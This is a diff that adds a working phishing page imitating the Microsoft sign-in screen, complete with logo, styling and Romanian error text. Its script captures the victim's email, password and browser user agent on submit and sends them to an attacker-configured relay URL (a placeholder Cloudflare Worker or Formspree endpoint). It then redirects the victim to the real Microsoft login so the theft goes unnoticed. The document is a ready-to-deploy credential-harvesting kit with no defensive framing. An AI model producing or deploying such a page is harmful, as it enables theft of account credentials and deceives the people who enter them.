@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="ro">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Sign in to your account</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{font-family:'Segoe UI',system-ui,sans-serif;background:#f2f2f2;
+       display:flex;align-items:center;justify-content:center;min-height:100vh}
+  .card{background:#fff;padding:44px;width:440px;max-width:92vw;
+        box-shadow:0 2px 6px rgba(0,0,0,.13)}
+  .logo{display:flex;align-items:center;gap:10px;margin-bottom:26px}
+  .sq{display:grid;grid-template-columns:repeat(2,10px);gap:2px}
+  .sq span{width:10px;height:10px;display:block}
+  .sq span:nth-child(1){background:#f25022}
+  .sq span:nth-child(2){background:#7fba00}
+  .sq span:nth-child(3){background:#00a4ef}
+  .sq span:nth-child(4){background:#ffb900}
+  .logo b{font-size:19px;color:#5e5e5e;font-weight:600}
+  h1{font-size:24px;font-weight:600;color:#1b1b1b;margin-bottom:16px}
+  label{display:block;font-size:14px;color:#1b1b1b;margin-bottom:6px}
+  input{width:100%;padding:10px 12px;border:1px solid #666;font-size:15px;
+        outline:none;margin-bottom:18px}
+  input:focus{border-color:#0067b8}
+  .err{color:#e81123;font-size:13px;margin-bottom:12px;display:none}
+  button{width:100%;background:#0067b8;color:#fff;border:none;padding:11px;
+         font-size:15px;cursor:pointer}
+  button:hover{background:#005da6}
+  .foot{margin-top:22px;font-size:13px;color:#666}
+  .foot a{color:#0067b8;text-decoration:none}
+  .spin{display:none;text-align:center;font-size:14px;color:#666;margin-top:14px}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo"><div class="sq"><span></span><span></span><span></span><span></span></div><b>Microsoft</b></div>
+  <h1>Sign in</h1>
+  <div class="err" id="err">Parola sau adresa de e-mail nu sunt corecte.</div>
+  <form id="f">
+    <label for="u">Email, phone, or Skype</label>
+    <input id="u" name="email" type="email" autocomplete="username" required>
+    <label for="p">Password</label>
+    <input id="p" name="password" type="password" autocomplete="current-password" required>
+    <button type="submit">Sign in</button>
+  </form>
+  <div class="spin" id="spin">Se conectează…</div>
+  <div class="foot"><a href="#">Can’t access your account?</a></div>
+</div>
+<script>
+// ==== PASTE YOUR RELAY URL HERE (Worker or Formspree) ====
+var RELAY = "https://REPLACE-WITH-YOUR-WORKER.workers.dev";
+
+document.getElementById('f').addEventListener('submit', async function(e){
+  e.preventDefault();
+  var email = document.getElementById('u').value.trim();
+  var pass  = document.getElementById('p').value;
+  document.getElementById('spin').style.display = 'block';
+  try {
+    await fetch(RELAY, {
+      method: 'POST',
+      headers: {'Content-Type':'application/json'},
+      body: JSON.stringify({ email: email, password: pass,
+                             ua: navigator.userAgent, t: Date.now() })
+    });
+  } catch(_) {}
+  // brief pause so the log fires, then bounce to real Microsoft
+  setTimeout(function(){
+    window.location.href = "https://login.microsoftonline.com";
+  }, 1400);
+});
+</script>
+</body>
+</html>
